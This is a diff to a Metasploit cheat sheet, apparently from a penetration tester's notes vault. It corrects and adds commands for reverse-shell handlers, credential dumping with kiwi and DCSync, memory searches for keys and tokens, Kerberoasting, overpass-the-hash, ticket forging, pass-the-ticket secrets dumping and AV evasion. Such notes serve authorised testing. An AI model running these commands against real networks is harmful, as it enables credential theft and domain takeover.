@@ -34,8 +34,8 @@ sudo msfdb status
 sudo msfdb run
 msfconsole -q
 
-# Recreate if broken
-msfdb reinit
+# Recreate if broken (msfdb refuses to run without root)
+sudo msfdb reinit
 cp /usr/share/metasploit-framework/config/database.yml ~/.msf4/
 sudo service postgresql restart
 msfconsole -q
@@ -92,9 +92,11 @@ grep -c meterpreter show payloads          # count matches
 search forge_ticket
 search PetitPotam
 search aka:printnightmare
+search -c kerberos                # -c hides the child rows (actions/targets/AKAs) when output is noisy
+search -S smb kerberos            # -S regex-filters the result table
 ```
 
-> [!tip] If a search comes up empty on 6.4+, the module genuinely isn't there — hierarchical search already covers aliases and actions, so you don't need to guess at alternate spellings the way you did on older versions.
+> [!tip] On 6.4+, a search for a technique's common name (PetitPotam, PrintNightmare, Zerologon) usually finds the module even when the path doesn't contain that name, because AKAs, actions and targets are searched too. An empty result still isn't proof the module is missing: words are matched literally (`eternal blue` ≠ `eternalblue`), so also try the CVE (`cve:`) before giving up.
 
 ---
 
@@ -141,7 +143,7 @@ jobs -k 1
 
 ```bash
 Staged   (/)  : windows/x64/meterpreter/reverse_tcp  — stager downloads payload
-Stageless(_)  : windows/x64/meterpreter_reverse_tcp   — all-in-one, no callback
+Stageless(_)  : windows/x64/meterpreter_reverse_tcp   — all-in-one: still calls back, but no second-stage download
 ```
 
 ### Set payload for a module
@@ -149,6 +151,7 @@ Stageless(_)  : windows/x64/meterpreter_reverse_tcp   — all-in-one, no callbac
 ```bash
 set PAYLOAD windows/x64/meterpreter/reverse_tcp
 set PAYLOAD linux/x64/shell_reverse_tcp
+set PAYLOAD osx/x64/meterpreter_reverse_tcp      # macOS (also osx/aarch64/… on Apple Silicon — check `show payloads`)
 ```
 
 ### multi/handler (catch any payload)
@@ -166,7 +169,7 @@ run -j
 
 ```bash
 set AutoRunScript post/multi/manage/shell_to_meterpreter   # auto-upgrade shell → meterpreter
-set AutoRunScript multi_console_command -cl "sysinfo;getuid"  # run multiple commands on connect
+set AutoRunScript multi_console_command -c "sysinfo,getuid"  # several commands: -c takes a COMMA list (or -r file.txt)
 ```
 
 > See [[Shells & Payloads]] for full msfvenom payload generation reference.
@@ -224,7 +227,8 @@ transport next                                      # rotate to the next transpo
 # HTTPS/bind payloads for when egress is filtered or you can't get a callback at all:
 #   windows/x64/meterpreter/reverse_https   — beacons out over TLS (firewall-friendly, looks like web)
 #   windows/x64/meterpreter/bind_tcp        — target LISTENS; you connect in (no outbound needed)
-set SessionCommunicationTimeout 0                   # don't auto-close a quiet session (long engagements)
+set SessionCommunicationTimeout 0                   # default 300s: a session silent that long is killed
+set SessionExpirationTimeout 0                      # default 1 week: hard kill even if it's active (multi-week tests)
 ```
 
 ### Privilege Escalation
@@ -316,18 +320,20 @@ load kiwi
 creds_all                  # dump all creds
 lsa_dump_sam               # SAM hashes
 lsa_dump_secrets           # LSA secrets
+dcsync_ntlm CORP\\krbtgt   # DCSync one account from the session (needs replication rights, e.g. a DA token)
 
 # Kerberos tickets on the host (6.4+) — Rubeus klist/dump equivalent
 run post/windows/manage/kerberos_tickets
 
-# Memory search (6.4+, Windows Meterpreter) — pull secrets out of process memory
-# without dropping a dumper to disk
-search_mem -r "password"
-search_mem -r "BEGIN RSA PRIVATE KEY"
-search_mem -p 1234 -r "Authorization: Bearer"    # scope to one PID
+# Memory search — a POST MODULE, not a meterpreter command (there is no `search_mem`)
+use post/multi/gather/memory_search
+set SESSION 1
+set REGEX "BEGIN RSA PRIVATE KEY"
+set PROCESS_IDS 1234                 # or PROCESS_NAMES_GLOB (default ssh*)
+run
 ```
 
-> [!tip] `search_mem` is worth trying when credentials aren't in the SAM/LSA — browser processes, agents, and line-of-business apps routinely hold tokens and passwords in cleartext memory long after login.
+> [!tip] `memory_search` is worth trying when credentials aren't in the SAM/LSA — browser processes, agents, and line-of-business apps routinely hold tokens and passwords in cleartext memory long after login.
 
 ### Persistence & Info Gathering
 
@@ -415,13 +421,23 @@ Metasploit 6.3 added a full Kerberos suite and 6.4 extended it — this covers a
 
 ```bash
 # --- Enumeration / roasting ---
-use auxiliary/gather/kerberos_enumusers      # user enum via AS-REQ (no failed-logon events)
-use auxiliary/gather/get_user_spns           # Kerberoast — request TGS for SPN accounts
+use auxiliary/gather/kerberos_enumusers      # user enum via AS-REQ (DOMAIN + USER_FILE) — no 4625 / no lockout tick
+use auxiliary/gather/kerberoast              # Kerberoast (old name get_user_spns still loads as an alias)
+set RHOSTS <dc-ip>
+set LDAPDomain corp.local                    # DOMAIN / USERNAME / PASSWORD also work — they're fallbacks
+set LDAPUsername <user>
+set LDAPPassword <pass>
+set TARGET_USER svc_sql                      # optional — roast one account instead of all
+run
+
+# --- Get a TGT from a hash / AES key / cert (overpass-the-hash) ---
+use auxiliary/admin/kerberos/get_ticket
+set ACTION GET_TGT                           # or GET_TGS (+ SPN) / GET_HASH (UnPAC-the-hash from a cert)
 set RHOSTS <dc-ip>
 set DOMAIN corp.local
 set USERNAME <user>
-set PASSWORD <pass>
-run
+set NTHASH <nt-hash>                         # or AES_KEY, or CERT_FILE (.pfx from ADCS abuse)
+run                                          # prints the .ccache path it saved to loot
 
 # --- Ticket forging (golden / silver / diamond / sapphire) ---
 use auxiliary/admin/kerberos/forge_ticket
@@ -442,20 +458,39 @@ run
 use auxiliary/gather/windows_secrets_dump
 set RHOSTS <dc-ip>
 set ACTION DOMAIN
-set Krb5Ccname /path/to/ticket.ccache
+set DOMAIN corp.local
+set SMB::Auth kerberos                       # Kerberos options only appear once this is set
+set SMB::Rhostname dc01.corp.local           # FQDN — Kerberos needs the hostname for the SPN
+set DomainControllerRhost <dc-ip>
+set SMB::Krb5Ccname /path/to/ticket.ccache   # protocol-scoped — LDAP::Krb5Ccname, WinRM::…, MSSQL::…
 run
+
+# --- Bring in a Rubeus ticket (kirbi ↔ ccache) ---
+use auxiliary/admin/kerberos/ticket_converter
+set InputPath /tmp/ticket.kirbi
+set OutputPath /tmp/ticket.ccache
+run
+
+# --- msf's own ticket cache (tickets obtained with KrbCacheMode read-write land here) ---
+klist                  # list cached tickets;  klist -v  verbose
+klist -d -i 3          # delete entry 3;  -a / -A  activate / deactivate
 ```
+
+> [!warning] msf **ignores the `KRB5CCNAME` environment variable**. It prints a warning and unsets it at startup (`lib/msfenv.rb`). You have to set the ticket per protocol through the datastore option `<PROTO>::Krb5Ccname`.
 
 | Datastore option | Purpose |
 |---|---|
-| `Krb5Ccname` | Path to a `.ccache` ticket — enables pass-the-ticket on supporting modules |
-| `KrbCacheMode` | How msf stores/reuses tickets it obtains (`read-write`, `none`, …) |
+| `SMB::Auth` / `LDAP::Auth` / … | `kerberos` switches the module to Kerberos auth and unhides the options below |
+| `<PROTO>::Krb5Ccname` | Path to a `.ccache` ticket: pass-the-ticket for that protocol |
+| `<PROTO>::Rhostname` | Target FQDN (builds the SPN) |
+| `KrbCacheMode` | Ticket cache use: `read-write` (default) / `read-only` / `write-only` / `none` |
 | `DomainControllerRhost` | Explicit DC when it can't be resolved from the domain |
-| `KerberosTicketTrace` | Print AS-REQ/AS-REP/TGS-REQ/TGS-REP as they go over the wire |
+| `KrbClockSkew` | Offset msf's Kerberos clock (`90s`, `-5m`, `1h`) so you don't have to change system time |
+| `KerberosTicketTrace` | Show the Kerberos exchange: `off` / `metadata` / `ticket` / `full` |
 
-> [!tip] `set KerberosTicketTrace true` is the debugging tool to reach for when Kerberos auth "just fails" — it shows the actual request/response exchange instead of a generic error, which usually pinpoints a clock-skew, SPN, or encryption-type mismatch immediately.
+> [!tip] `set KerberosTicketTrace full` is the debugging tool to reach for when Kerberos auth "just fails". It shows the actual request/response exchange instead of a generic error, which usually pinpoints a clock-skew, SPN, or encryption-type mismatch right away. (It's an enum now; older notes saying `true` are out of date.)
 
-> [!note] Kerberos is clock-sensitive — more than ~5 minutes of skew against the DC and every ticket operation fails regardless of correct credentials. Sync first: `sudo ntpdate <dc-ip>` or `sudo rdate -n <dc-ip>`.
+> [!note] Kerberos is clock-sensitive. More than ~5 minutes of skew against the DC and every ticket operation fails, even with correct credentials. Inside msf, use `set KrbClockSkew <offset>` (work out the offset from the DC's time, e.g. `nmap -p445 --script smb2-time`). For other tools, sync the box: `sudo ntpdate <dc-ip>` / `sudo rdate -n <dc-ip>`, or `faketime` per process (see [[Services/Network Management/NTP|NTP]]).
 
 > [!note] Ticket forging needs material you must already have — `krbtgt` hash for golden, service-account hash for silver, valid domain creds for diamond/sapphire. See [[Services/Active Directory/Kerberos|Kerberos]] for how each is obtained and which to prefer.
 
@@ -468,7 +503,7 @@ run
 ~/.msf4/modules/exploits/linux/http/mymodule.rb
 
 # Or in framework dir (match folder structure by type):
-/usr/share/metasploit-framework/modules/exploits/unix/webapp/nagios3_cmd.rb
+/usr/share/metasploit-framework/modules/exploits/unix/webapp/nagios3_history_cgi.rb
 
 # Rules:
 # - snake_case filename
@@ -578,7 +613,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=tun0 LPORT=4444 \
 msfvenom --list formats
 ```
 
-> [!warning] `shikata_ga_nai` (x86/x64 xor) is heavily signatured — AV vendors have had the decoder stubs for years. For real evasion, pipe msfvenom shellcode into a custom loader (Donut, ScareCrow, Freeze.rs) rather than relying on `-e`. See [[AV & EDR Evasion]].
+> [!warning] Encoders are not evasion. `x86/shikata_ga_nai` and the x64 xor family are heavily signatured; AV vendors have had the decoder stubs for years. For real evasion, pipe msfvenom shellcode into a custom loader (Donut, ScareCrow, Freeze.rs) rather than relying on `-e`. See [[AV & EDR Evasion]].
 
 > [!note] Windows Meterpreter gained **indirect syscalls** in 6.4, which bypasses userland API hooking used by many EDRs. It raises the floor but doesn't make the session invisible — the payload still has to land, and behavioural/ETW-based detection is unaffected.
 
@@ -593,8 +628,9 @@ msfconsole -q
 # Run a module non-interactively
 msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST tun0; set LPORT 4444; set ExitOnSession false; run -j"
 
-# Check VirusTotal detection on payload
-msf-virustotal -k <api_key> -f payload.exe
+# Check VirusTotal detection — ⚠ an upload shares the sample with every AV vendor and burns the payload.
+# -q does a hash lookup only (no upload):
+msf-virustotal -k <api_key> -q -f payload.exe
 
 # List all payloads for an arch/platform
 msfvenom -l payloads | grep "windows/x64"
@@ -626,8 +662,11 @@ msfvenom -l encoders
 | Forward port | `portfwd add -l 8080 -p 80 -r 192.168.1.10` |
 | Forge Kerberos ticket | `use auxiliary/admin/kerberos/forge_ticket` (golden/silver/diamond/sapphire) |
 | Dump host's Kerberos tickets | `run post/windows/manage/kerberos_tickets` |
-| Trace Kerberos exchange | `set KerberosTicketTrace true` |
-| Search process memory (6.4+) | `search_mem -r "password"` |
+| Trace Kerberos exchange | `set KerberosTicketTrace full` |
+| Pass-the-ticket (SMB) | `set SMB::Auth kerberos; set SMB::Krb5Ccname <file.ccache>` |
+| Fix Kerberos clock skew in msf | `set KrbClockSkew 5m` |
+| Overpass-the-hash → TGT | `use auxiliary/admin/kerberos/get_ticket` (`ACTION GET_TGT`, `NTHASH`) |
+| Search process memory | `use post/multi/gather/memory_search` (`REGEX`, `PROCESS_IDS`) |
 | Migrate for stability | `migrate -N explorer.exe` |
 | Impersonate a token (incognito) | `load incognito; list_tokens -u; impersonate_token 'CORP\\Administrator'` |
 | Add HTTPS fallback transport | `transport add -t reverse_https -l tun0 -p 8443` |
@@ -635,5 +674,5 @@ msfvenom -l encoders
 ---
 
 *Created: 2026-03-02*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-10-11*
+*Model: claude-opus-5-5*
